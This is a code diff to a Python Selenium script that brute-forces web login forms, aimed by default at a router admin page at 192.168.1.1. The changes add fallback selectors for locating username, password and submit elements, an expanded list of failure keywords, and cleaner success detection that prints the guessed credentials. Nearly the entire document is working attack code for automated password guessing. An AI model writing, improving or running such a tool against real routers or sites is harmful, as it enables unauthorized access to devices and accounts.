@@ -7,11 +7,13 @@ from selenium.webdriver.firefox.options import Options
 from selenium.webdriver.common.by import By
 from selenium.webdriver.support.ui import WebDriverWait
 from selenium.webdriver.support import expected_conditions as EC
+from selenium.common.exceptions import NoSuchElementException, TimeoutException
 
 # ANSI Colors
 YELLOW = "\033[93m"
 BLUE = "\033[94m"
 GREEN = "\033[92m"
+RED = "\033[91m"
 RESET = "\033[0m"
 
 lines = [
@@ -40,60 +42,97 @@ def is_read_only(element):
 def wait_for_editable_input(driver, by, value):
     WebDriverWait(driver, 10).until(lambda d: not is_read_only(d.find_element(by, value)))
 
-def brute(username, password, combinations_tested, total_combinations, driver, url, expression, username_element_type, u_name, password_element_type, p_word, button_element_type, button):
+# Helper function to find element with multiple fallback methods
+def find_element_with_fallbacks(driver, by_type, value):
+    """
+    Try to find an element using different methods in a fallback sequence.
+    """
+    # Try the primary method first
+    try:
+        return driver.find_element(by_type, value)
+    except NoSuchElementException:
+        pass
+
+    # Try generic selectors as fallbacks
+    fallback_methods = [
+        (By.XPATH, f"//*[contains(@*, '{value}')]"),
+        (By.XPATH, "//button[@type='submit']"),
+        (By.XPATH, "//input[@type='submit']"),
+        (By.XPATH, "//button[contains(@class, 'btn')]"),
+        (By.XPATH, "//button[contains(@class, 'login')]"),
+        (By.XPATH, "//button[contains(text(), 'Login')]"),
+        (By.XPATH, "//button[contains(text(), 'Sign In')]"),
+        (By.XPATH, "//input[@value='Login']"),
+        (By.XPATH, "//input[@value='Sign In']")
+    ]
+
+    for method, selector in fallback_methods:
+        try:
+            return driver.find_element(method, selector)
+        except NoSuchElementException:
+            continue
+
+    raise NoSuchElementException(f"Element with '{value}' not found using any method")
+
+def brute(username, password, combinations_tested, total_combinations, driver, url, expression,
+          username_element_type, u_name, password_element_type, p_word, button_element_type, button):
     try:
         driver.get(url)
         print(colored_print("\nPage loaded successfully", GREEN))
 
-        driver.implicitly_wait(10)
+        print(colored_print("Locating username input field...", BLUE))
 
-        print(colored_print("Waiting for username input field to become visible...", BLUE))
+        # Use fallback finder for username
+        username_input = find_element_with_fallbacks(driver, username_element_type, u_name)
+        print(colored_print("Username input field found", YELLOW))
 
-        username_input = WebDriverWait(driver, 10).until(
-            EC.visibility_of_element_located((username_element_type, u_name))
-        )
-        print(colored_print("Username input field found and visible", YELLOW))
+        # Use fallback finder for password
+        password_input = find_element_with_fallbacks(driver, password_element_type, p_word)
 
-        # Wait for the input field to become editable
-        wait_for_editable_input(driver, username_element_type, u_name)
-
-        password_input = driver.find_element(password_element_type, p_word)
-
-        # Wait for the password input field to become editable
-        wait_for_editable_input(driver, password_element_type, p_word)
-
+        # Clear fields and enter credentials
         username_input.clear()
         username_input.send_keys(username)
         password_input.clear()
         password_input.send_keys(password)
 
+        # Submit the form
         try:
-            submit_button = driver.find_element(button_element_type, button)
+            submit_button = find_element_with_fallbacks(driver, button_element_type, button)
             submit_button.click()
             print(colored_print("Form submission successful", GREEN))
-            time.sleep(5)
         except Exception as e:
-            print("Error clicking submit button:", e)
+            print(colored_print(f"Error clicking submit button: {e}", RED))
+            return False
 
-        time.sleep(2)
+        # Wait for page load
+        time.sleep(3)
 
         driver_lower_content = driver.page_source.lower()
-        
-        if not any(item in driver_lower_content for item in expression):
+
+        # Check for successful login
+        success = not any(item in driver_lower_content for item in expression)
+
+        if success:
             print("\nBrute Forcing...")
             print("[+] Username: ", username)
             print("[+] Password: ", password)
-            print("Server Response:", driver.page_source)
-            sys.exit()
+            print(colored_print("Success! Login successful!", GREEN))
+            print("Server Response:", driver.page_source[:500])
+            return True
         else:
-            print("Success condition not met")
-            print(driver_lower_content)
-            
+            print(f"Login failed.")
+
+            # Debug: Show what expressions were found
             found_items = [item for item in expression if item in driver_lower_content]
-            print("Found items in HTML that prevented success:", found_items)
+            if found_items:
+                print(f"Error messages found: {', '.join(found_items)}")
+            return False
+    except TimeoutException:
+        print(colored_print("Timeout waiting for page to load", RED))
+        return False
     except Exception as e:
-        print("Error using Selenium:", e)
-        sys.exit(1)
+        print(colored_print(f"Error using Selenium: {e}", RED))
+        return False
 
 def main():
     usage = input("Show URL usage? y/n: ")
@@ -108,7 +147,7 @@ def main():
     url = get_user_input('http://192.168.1.1', "Router's ip (default: http://192.168.1.1) : ", RESET)
     print("\r")
 
-    expression = {b"error", b"incorrect", b"failure", b"try", b"again", b"invalid"}  # Add your own error messages here
+    expression = {"error", "incorrect", "failure", "try", "again", "invalid", "upgrade", "outdated", "browser", "denied", "unauthorized"}
 
     u_name = get_user_input("username", "Username html element name (default: username): ", YELLOW)
     username_element_type = get_user_input("i", "Is username element an id or a name? (i/n): ", YELLOW)
@@ -170,7 +209,10 @@ def main():
                 combinations_tested += 1
                 sys.stdout.write("\nCombinations tested: %d/%d" % (combinations_tested, total_combinations))
                 sys.stdout.flush()
-                brute(username, password, combinations_tested, total_combinations, driver, url, expression, username_element_type, u_name, password_element_type, p_word, button_element_type, button)
+                success = brute(username, password, combinations_tested, total_combinations, driver, url, expression,
+                               username_element_type, u_name, password_element_type, p_word, button_element_type, button)
+                if success:
+                    sys.exit()
     except KeyboardInterrupt:
         print("\n\033[91mExiting...\033[0m")
     finally:
